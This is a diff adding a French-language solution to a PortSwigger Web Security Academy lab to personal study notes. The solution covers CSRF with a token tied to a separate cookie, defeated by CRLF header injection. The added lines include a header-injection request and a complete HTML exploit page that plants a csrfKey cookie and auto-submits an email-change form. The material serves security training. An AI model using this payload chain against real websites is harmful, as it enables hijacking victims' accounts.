@@ -240,7 +240,30 @@ You have two accounts on the application that you can use to help design your at
 - `carlos:montoya`
 
 #### Solution
+1. Login `wiener:peter`. Observer dans Burp la requête de changement d'email et noter :
+   - Le cookie `csrfKey=<K>` (séparé de `session`).
+   - La valeur du champ `csrf=<T>` dans le formulaire.
+   - `<T>` reste identique tant que `<K>` ne change pas.
 
+2. Confirmer la CRLF injection dans Repeater :
+   ```
+   GET /?search=foo%0d%0aSet-Cookie:%20csrfKey=INJECTED%3b%20SameSite=None HTTP/1.1
+   ```
+   Attendu : un `Set-Cookie: csrfKey=INJECTED; SameSite=None; Secure; HttpOnly` dans la réponse.
+3. Exploit HTML :
+   ```html
+   <html>
+     <body>
+       <form action="https://<lab-id>.web-security-academy.net/my-account/change-email" method="POST">
+         <input type="hidden" name="email" value="pwned@attacker.net">
+         <input type="hidden" name="csrf" value="<T>">
+       </form>
+       <img src="https://<lab-id>.web-security-academy.net/?search=foo%0d%0aSet-Cookie:%20csrfKey=<K>%3b%20SameSite=None" onerror="document.forms[0].submit()">
+     </body>
+   </html>
+   ```
+   L'ordre importe : le `<img>` déclenche la requête d'injection, `onerror` ne se déclenche qu'après traitement des `Set-Cookie`, puis `submit()` part avec le `csrfKey=<K>` injecté + cookie de session victime + `csrf=<T>` dans le body.
+4. Exploit server : `Store`, puis `Deliver exploit to victim`. Suivre `/deliver-to-victim` si le lab tarde à valider.
 
 
 ## Mes notes
